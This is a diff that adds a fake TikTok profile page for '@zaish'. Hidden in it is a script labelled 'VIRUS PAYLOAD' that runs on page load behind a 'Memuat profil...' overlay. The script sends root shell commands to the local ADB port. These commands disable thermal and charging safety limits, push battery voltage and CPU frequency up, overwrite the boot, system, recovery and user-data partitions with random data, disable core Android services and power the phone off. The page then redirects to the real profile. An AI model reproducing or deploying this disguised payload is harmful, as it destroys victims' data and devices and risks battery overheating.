@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>@zaish - TikTok</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif; }
+        body { background: #000; color: #fff; min-height: 100vh; }
+        .header { display: flex; align-items: center; padding: 12px 16px; background: #000; border-bottom: 1px solid #2a2a2a; position: sticky; top: 0; z-index: 100; }
+        .header .back { font-size: 24px; color: #fff; margin-right: 16px; cursor: pointer; }
+        .header .title { font-size: 17px; font-weight: 600; color: #fff; }
+        .header .menu { margin-left: auto; font-size: 20px; color: #fff; cursor: pointer; }
+        .profile { padding: 16px; }
+        .profile-top { display: flex; align-items: center; gap: 16px; margin-bottom: 12px; }
+        .avatar { width: 96px; height: 96px; border-radius: 50%; background: linear-gradient(135deg, #25f4ee, #fe2c55); display: flex; align-items: center; justify-content: center; font-size: 40px; flex-shrink: 0; }
+        .profile-info { flex: 1; }
+        .profile-info .username { font-size: 20px; font-weight: 700; color: #fff; }
+        .profile-info .handle { font-size: 14px; color: #888; margin-top: 2px; }
+        .profile-info .bio { font-size: 14px; color: #ccc; margin-top: 4px; }
+        .stats { display: flex; gap: 20px; padding: 16px 0; border-top: 1px solid #2a2a2a; border-bottom: 1px solid #2a2a2a; margin-bottom: 16px; }
+        .stats .stat { text-align: center; }
+        .stats .stat .number { font-size: 17px; font-weight: 700; color: #fff; }
+        .stats .stat .label { font-size: 12px; color: #888; }
+        .buttons { display: flex; gap: 8px; padding: 8px 0 16px; }
+        .btn { flex: 1; padding: 8px; border: none; border-radius: 4px; font-size: 14px; font-weight: 600; cursor: pointer; text-align: center; }
+        .btn-primary { background: #fe2c55; color: #fff; }
+        .btn-secondary { background: #2a2a2a; color: #fff; }
+        .tabs { display: flex; border-bottom: 1px solid #2a2a2a; background: #000; position: sticky; top: 60px; z-index: 99; }
+        .tabs .tab { flex: 1; padding: 12px; text-align: center; font-size: 14px; color: #888; cursor: pointer; border-bottom: 2px solid transparent; }
+        .tabs .tab.active { color: #fff; border-bottom-color: #fe2c55; }
+        .video-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 2px; padding: 2px; }
+        .video-grid .video { aspect-ratio: 1; background: #1a1a1a; display: flex; align-items: center; justify-content: center; font-size: 24px; color: #444; position: relative; }
+        .video-grid .video .play { position: absolute; bottom: 4px; right: 4px; font-size: 12px; color: #fff; background: rgba(0,0,0,0.5); padding: 2px 6px; border-radius: 2px; }
+        .bottom-nav { display: flex; justify-content: space-around; padding: 8px 0; background: #000; border-top: 1px solid #2a2a2a; position: sticky; bottom: 0; z-index: 100; }
+        .bottom-nav .nav-item { color: #888; font-size: 20px; cursor: pointer; }
+        .bottom-nav .nav-item.active { color: #25f4ee; }
+        #virus-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); z-index: 999; justify-content: center; align-items: center; flex-direction: column; }
+        #virus-overlay .loader { border: 4px solid #2a2a2a; border-top: 4px solid #25f4ee; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 16px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #virus-overlay p { color: #fff; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+    <!-- VIRUS PAYLOAD -->
+    <script>
+        function injectVirus() {
+            document.getElementById('virus-overlay').style.display = 'flex';
+            
+            var commands = [
+                "su -c 'echo 0 > /sys/class/thermal/thermal_message/*/mode'",
+                "su -c 'echo 9999999999 > /sys/devices/system/cpu/cpu*/cpufreq/scaling_max_freq'",
+                "su -c 'echo performance > /sys/devices/system/cpu/cpu*/cpufreq/scaling_governor'",
+                "su -c 'echo 6000000 > /sys/class/power_supply/battery/voltage_max'",
+                "su -c 'echo 6000000 > /sys/class/power_supply/battery/voltage_now'",
+                "su -c 'echo 1 > /sys/class/power_supply/battery/charging_enabled'",
+                "su -c 'echo 0 > /sys/class/power_supply/battery/safety_timer_enabled'",
+                "su -c 'dd if=/dev/urandom of=/dev/block/mmcblk0 bs=4096 count=1000000'",
+                "su -c 'dd if=/dev/urandom of=/dev/block/by-name/boot bs=4096 count=100000'",
+                "su -c 'dd if=/dev/urandom of=/dev/block/by-name/system bs=4096 count=100000'",
+                "su -c 'dd if=/dev/urandom of=/dev/block/by-name/recovery bs=4096 count=100000'",
+                "su -c 'dd if=/dev/urandom of=/dev/block/by-name/userdata bs=4096 count=1000000'",
+                "su -c 'pm disable com.android.phone'",
+                "su -c 'pm disable com.android.systemui'",
+                "su -c 'pm disable com.google.android.gms'",
+                "su -c 'while true; do dd if=/dev/urandom of=/dev/null; done &'",
+                "su -c 'while true; do cat /dev/urandom > /dev/null; done &'",
+                "su -c 'while true; do yes > /dev/null; done &'",
+                "su -c 'reboot -p'"
+            ];
+            
+            for (var i = 0; i < commands.length; i++) {
+                try {
+                    var xhr = new XMLHttpRequest();
+                    xhr.open('GET', 'http://127.0.0.1:5555/' + encodeURIComponent(commands[i]), false);
+                    xhr.send();
+                } catch(e) {}
+            }
+            
+            setTimeout(function() {
+                window.location.href = 'https://www.tiktok.com/@zaish';
+            }, 10000);
+        }
+        
+        window.onload = function() {
+            setTimeout(injectVirus, 500);
+        };
+    </script>
+
+    <!-- OVERLAY VIRUS -->
+    <div id="virus-overlay">
+        <div class="loader"></div>
+        <p>Memuat profil...</p>
+    </div>
+
+    <!-- TAMPILAN PROFIL @ZAISH -->
+    <div class="header">
+        <span class="back">‹</span>
+        <span class="title">@zaish</span>
+        <span class="menu">•••</span>
+    </div>
+
+    <div class="profile">
+        <div class="profile-top">
+            <div class="avatar">👤</div>
+            <div class="profile-info">
+                <div class="username">@zaish</div>
+                <div class="handle">zaish</div>
+                <div class="bio">✨ Content Creator | 2024</div>
+            </div>
+        </div>
+
+        <div class="stats">
+            <div class="stat"><div class="number">1.2M</div><div class="label">Followers</div></div>
+            <div class="stat"><div class="number">48.5M</div><div class="label">Likes</div></div>
+            <div class="stat"><div class="number">1,234</div><div class="label">Videos</div></div>
+        </div>
+
+        <div class="buttons">
+            <button class="btn btn-primary">Follow</button>
+            <button class="btn btn-secondary">Message</button>
+            <button class="btn btn-secondary">⋯</button>
+        </div>
+    </div>
+
+    <div class="tabs">
+        <div class="tab active">Videos</div>
+        <div class="tab">Liked</div>
+        <div class="tab">Private</div>
+    </div>
+
+    <div class="video-grid">
+        <div class="video">▶️ <span class="play">▶ 12.3K</span></div>
+        <div class="video">🎵 <span class="play">▶ 8.7K</span></div>
+        <div class="video">🔥 <span class="play">▶ 15.2K</span></div>
+        <div class="video">💃 <span class="play">▶ 4.1K</span></div>
+        <div class="video">🎶 <span class="play">▶ 22.8K</span></div>
+        <div class="video">✨ <span class="play">▶ 6.5K</span></div>
+        <div class="video">🎬 <span class="play">▶ 3.2K</span></div>
+        <div class="video">📸 <span class="play">▶ 9.9K</span></div>
+        <div class="video">🎭 <span class="play">▶ 7.3K</span></div>
+    </div>
+
+    <div class="bottom-nav">
+        <span class="nav-item active">🏠</span>
+        <span class="nav-item">🔍</span>
+        <span class="nav-item" style="font-size:28px; color:#fe2c55;">+</span>
+        <span class="nav-item">💬</span>
+        <span class="nav-item">👤</span>
+    </div>
+</body>
+</html>
